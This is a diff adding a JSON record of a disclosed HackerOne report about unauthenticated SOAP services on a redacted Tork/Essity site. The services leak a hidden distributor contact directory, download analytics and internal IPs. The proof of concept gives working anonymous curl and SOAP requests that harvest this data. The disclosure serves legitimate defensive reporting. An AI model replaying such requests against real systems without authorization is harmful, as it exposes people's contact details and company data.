@@ -1,0 +1,114 @@
+{
+  "id": 3794259,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC8zNzk0MjU5",
+  "url": "https://hackerone.com/reports/3794259",
+  "title": "Unauthenticated .NET SOAP services on www.████████ expose a hidden B2B distributor directory and global download analytics",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "high",
+  "readable_substate": "Resolved",
+  "created_at": "2026-06-10T14:58:37.329Z",
+  "submitted_at": "2026-06-10T14:58:38.267Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "deivizzzz",
+    "url": "/deivizzzz",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/7reej5wssxo4fxv8xctdcbz1tves/0310d38ec7d2e5369a68b98d485ef968a8332e5fbe896c6e25a8bb74657aa775"
+    },
+    "is_me?": false,
+    "cleared": true,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 109248,
+    "url": "https://hackerone.com/essity",
+    "handle": "essity",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/wds9tsdw2rclypa3m596vwa57zq0/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/wds9tsdw2rclypa3m596vwa57zq0/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Essity",
+      "twitter_handle": "",
+      "website": "http://essity.com",
+      "about": ""
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-12-03T08:24:16.581Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-12-03T08:18:46.027Z",
+  "team_member_agreed_on_going_public_at": "2026-12-03T08:24:16.311Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\nwww.████████ serves ASP.NET ASMX SOAP services under `/api/services/` and `/api/Services/` to anonymous requests (no token, cookie, or Referer). `DistributorService.GetDistributors` returns the full ████████ distributor directory (51 records: company name, address, city, ZIP, business email, phone, GPS, ERP `soldTo`) despite the site config `isDistributorVisible:\"false\"` (UI-hidden, backend still serves it). `TrackingService.GetAllDownloadsInfo` returns global file-download analytics across all Tork/Essity markets (739,813 records) on the same surface. `RedisService` echoes the internal IP `████████`; the homepage config exposes the Azure origin `████████`. \n\n## PoC\n\nAnonymous; header `X-HackerOne-Research: larocas` included, removing it changes nothing. The ASMX services gzip unconditionally, so `--compressed` is required.\n\n**1. Hidden distributor directory (lead)** — `HTTP/2 200`, `application/json`, 51 records, each with non-null business email and phone:\n```\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" \\\n  \"https://www.████████/api/Services/DistributorService.asmx/GetDistributors\"\n```\nFirst record (email masked here, full in live response):\n```json\n{\"name\":\"████████  \",\"address\":\"████████\",\"city\":\"████████\",\"zip\":\"████████\",\"phone\":\"████████\",\n \"email\":\"████████\",\"lon\":\"████████\",\"lat\":\"████████\",\"soldTo\":\"\",\n \"id\":\"████████\",\"lastModifiedDate\":\"2021-04-15T15:09:47.3775605+02:00\"}\n```\n████████\n\nServed despite the feature being UI-disabled:\n```\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" \"https://www.████████/\" | grep isDistributorVisible\n# \"isDistributorVisible\": \"false\",\n```\n████████\n**2. Public WSDLs** — `200`, valid `<wsdl:definitions>` for DistributorService, TrackingService, RedisService, SearchService (the other services return HTTP 500):\n```\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" \\\n  \"https://www.████████/api/Services/DistributorService.asmx?WSDL\"\n```\n████████\n**3. Global download analytics (TrackingService)** — per-market call (avoids the 134 MB full set):\n```\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" -H \"Content-Type: text/xml; charset=utf-8\" \\\n  -H 'SOAPAction: \"http://tempuri.org/GetTrackingStatusByMarket\"' \\\n  --data '<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><GetTrackingStatusByMarket xmlns=\"http://tempuri.org/\"><market>br</market></GetTrackingStatusByMarket></soap:Body></soap:Envelope>' \\\n  \"https://www.████████/api/services/TrackingService.asmx\"\n# [{\"fileName\":\"566008_Tork Dispensador de Sacos para Toalhas Sani\",\"timesDownloaded\":1,\"market\":\"br\"}, ...]\n```\n████████\nThe unfiltered `GetAllDownloadsInfo` returns 739,813 records (~134 MB) across all 50 markets on the same anonymous surface (confirmed reachable, not re-pulled to avoid load).\n\n**4. Internal-infrastructure disclosure** — the homepage config exposes the Azure origin, and `RedisService` echoes the internal caller IP in plaintext:\n```\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" \"https://www.████████/\" | grep prodlvweb001\n# \"searchCategories\": \"https://████████/tork/tork_online_br_pt_br/productcategories...\n\ncurl -s --compressed -H \"X-HackerOne-Research: larocas\" \\\n  \"https://www.████████/api/services/RedisService.asmx/GetProductNavigation?market=br\"\n# user host address ████████\n```\n`████████` is the internal Azure reverse-proxy address (RFC1918) the backend sees as the request origin.\n\n████████\n\n## Impact\n\nA single anonymous request enumerates the entire ████████ distributor directory (51 distributors with business email, phone, postal address, GPS, and ERP `soldTo`), despite the feature being UI-disabled; the contact emails are natural-person business contacts under Brazilian LGPD, the floor that holds this at Medium (C:L). The same surface harvests global download analytics across all markets (739,813 records, per-market/per-document volumes = competitive business intelligence) and leaks internal infrastructure (`████████`, `████████`).",
+  "weakness": {
+    "id": 147,
+    "name": "Missing Authentication for Critical Function"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 1,
+  "voters": [
+    "2026"
+  ],
+  "severity": {
+    "rating": "high",
+    "author_type": "User"
+  },
+  "structured_scope": {
+    "databaseId": 992307,
+    "asset_type": "URL",
+    "asset_identifier": "https://torkbr.com.br",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
